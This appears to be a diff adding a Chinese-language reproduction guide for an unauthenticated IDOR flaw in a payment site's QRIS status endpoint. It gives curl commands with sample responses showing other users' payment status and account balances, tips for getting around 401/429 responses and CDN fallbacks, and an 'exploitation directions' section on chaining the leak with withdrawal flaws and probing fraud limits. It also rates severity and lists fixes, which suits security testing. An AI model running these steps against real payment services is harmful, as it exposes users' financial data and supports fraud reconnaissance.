@@ -1,0 +1,60 @@
+# 支付状态查询接口匿名可读（IDOR / 无鉴权）复现手册
+
+## 一、前置条件
+- 目标为自研 JSON API 收单站：Express 风格 `/api/*`，常规业务走 `Authorization: Bearer <token>`，但 QRIS 支付子路径 `/api/payment/qris/*` 的鉴权实现不全。
+- 直连目标 HTTPS（代理环境加 `--noproxy '*'`），带浏览器 UA（curl_cffi chrome131 类）。
+- 要打的接口需要一个**已知的交易 ID**：`transactionId`（形如 `DEP-9xxxxx`）或 `paymentId`（形如 `pay_<hex>`）。
+- ID 获取途径：自己建单回执、会员端支付/查询链接、他人转发的支付状态 URL、前端 js 里残留的单号、日志/Referer。
+
+## 二、接口契约（指纹）
+- 建单：`POST /api/payment/qris/create`，header `Authorization: Bearer <token>`，body `{"amount":10000,"username":"<你的用户名>"}`
+ → 200 回执含 `target128.example.com`（transactionId）与 `transaction.paymentId`。
+- 查状态：`GET /api/payment/qris/status/{txId}` —— **此处即缺陷：不带任何 Authorization/cookie 也返回数据**。
+ - `{txId}` 可填 transactionId 或 paymentId，两种都认。
+ - 响应体字段：`success` / `status`（pending|paid|...）/ `paid`(bool) / `amount` / `newBalance`（该单所属账户当前余额）。
+
+## 三、实测请求 / 命令（去敏）
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 ... Chrome/131 ...'
+B=https://TARGET
+
+# STEP1 自己建单，拿到 transactionId 与 paymentId（需要自注册账号的 token）
+curl -sS --noproxy '*' -A "$UA" -H "Authorization: Bearer <token>" -H 'Content-Type: application/json' \
+ -d '{"amount":10000,"username":"<your_username>"}' $B/api/payment/qris/create
+# → 200 {"success":true,"transaction":{"id":"DEP-944531","paymentId":"pay_920eef89cbb18e26",...}}
+
+# STEP2 无鉴权读状态（不带 Authorization / 不带 Cookie）
+curl -sS --noproxy '*' -A "$UA" $B/api/payment/qris/status/DEP-944531
+# → 200 {"success":true,"status":"pending","paid":false,"amount":10326,"newBalance":10000}
+
+# STEP3 换 paymentId 同样无鉴权可读
+curl -sS --noproxy '*' -A "$UA" $B/api/payment/qris/status/pay_920eef89cbb18e26
+# → 200 同上结构
+
+# STEP4 负控：随机/相邻 ID 应 404（证明不是模糊匹配兜底）
+curl -sS --noproxy '*' -A "$UA" $B/api/payment/qris/status/DEP-937687
+# → 404 {"success":false,"message":"Transaksi tidak ditemukan"}
+```
+
+## 四、判据
+1. **无鉴权可读成立**：不带 `Authorization`/cookie 请求 `status/{已知ID}` 返回 200 且 body 含 `status`+`amount`+`newBalance`。
+ - 强证据：同时回显 `newBalance` = 泄露的不只是单条状态，而是该账户当前余额。
+2. **两种标识都认**：transactionId 与 paymentId 均返回同一单数据（说明查询只按 ID 命中、无归属校验）。
+3. **负控对照**：相邻/随机 ID 返回 404 `Transaksi tidak ditemukan`；说明 ID 空间非连续，危害限于「已知 ID」场景 → 定 medium 而非 high。
+
+## 五、失败与常见原因
+- 恒 404：ID 格式不对或已过期清理；transactionId 形如 `DEP-\d+`、paymentId 形如 `pay_[0-9a-f]+`，注意大小写与前缀。
+- 返回 401：部分部署把 status 也纳入了 Bearer 中间件（已修复）→ 该路径失效，改看是否泄露单号的其他接口。
+- 返回 SPA 首页 HTML（~大块 `<html>`）：请求打到 CDN/SPA 兜底而非 API，检查 Host/路径前缀或改用 `--resolve` 钉源站 IP。
+- `newBalance` 字段缺失：该站不同版本字段名可能是 `balance`/`saldo`，抓全 JSON 看实际键名。
+- 建单阶段 429/验证码：只影响 STEP1 拿 ID；若已有他人 ID 可跳过建单直接 STEP2。
+
+## 六、影响与利用方向（结合资金面）
+- 读他人订单支付状态与余额 → 判断某容器/账户是否已充值、余额多少，可用于后续资金面链路（充值归属、限额判断）侦察。
+- 若与其他缺陷（如提现受理、后台未鉴权）串联，可把「余额」当作资金来源/规模探针，辅助确定单笔/日限额与风控阈值。
+- 单独看仅是「支付记录缺乏访问控制」，不直接造成资金损失 → medium。
+
+## 七、修复建议
+- `status/{txId}` 必须校验会话，且校验该单归属当前用户（`WHERE txId=? AND user_id=session.user`）；后台/客服查单走独立带权限接口。
+- 不要在支付状态响应里返回 `newBalance` 等账户级字段；状态查询只需 `status`/`paid`/`amount`。
+- transactionId / paymentId 使用不可枚举的随机串，并做频率限制防遍历。
